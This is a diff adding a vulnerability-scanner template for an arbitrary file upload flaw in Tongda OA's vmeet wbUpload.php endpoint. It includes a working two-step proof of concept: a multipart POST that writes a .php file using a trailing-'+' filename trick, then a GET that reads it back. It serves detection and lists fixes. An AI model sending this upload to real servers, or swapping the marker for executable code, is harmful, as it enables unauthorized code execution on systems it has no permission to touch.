@@ -1,0 +1,76 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3191
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /general/vmeet/wbUpload.php?fileName=tssvrfy1.php+
+    Headers: 'Content-Type: multipart/form-data; boundary=TssBoundary7361'
+    PostData: "--TssBoundary7361\r\nContent-Disposition: form-data; name=\"Filedata\"; filename=\"1.png\"\r\nContent-Type: image/png\r\n\r\ntsstest123\r\n--TssBoundary7361--\r\n"
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /general/vmeet/wbUpload/tssvrfy1.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tsstest123
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 78
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - php
+Tags:
+  - file-upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 通达OA vmeet存在前台任意文件上传漏洞
+    Description: |-
+      通达OA（Office Anywhere网络智能办公系统）是由北京通达信科科技有限公司自主研发的协同办公自动化软件，是与中国企业管理实践相结合形成的综合管理办公平台。通达OA为各行业不同规模的众多用户提供信息化管理能力，包括流程审批、行政办公、日常事务、数据统计分析、即时通讯、移动办公等，帮助广大用户降低沟通和管理成本，提升生产和决策效率。通达OA /general/vmeet/wbUpload.php存在任意文件上传漏洞，攻击者通过漏洞可以执行服务器任意命令控制服务器权限。
+      按预期响应特征判定：响应包含特征串「tsstest123」即判定。 依据：原文请求与回读路径（通达OA 2011，前台）：fileName 查询参数控制保存名（fileName=test1.php+ 保存为 wbUpload/test1.php，尾部 +/空格 为 Windows 处理技巧）；回读证据为正文回显上传内容标记 tsstest123。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: app.name="通达 OA" - 特征
+  en:
+    Name: Tongda OA Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Judged by expected response signature: "tsstest123".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: Tongda OA
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/qr29bd3oil41tqag
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
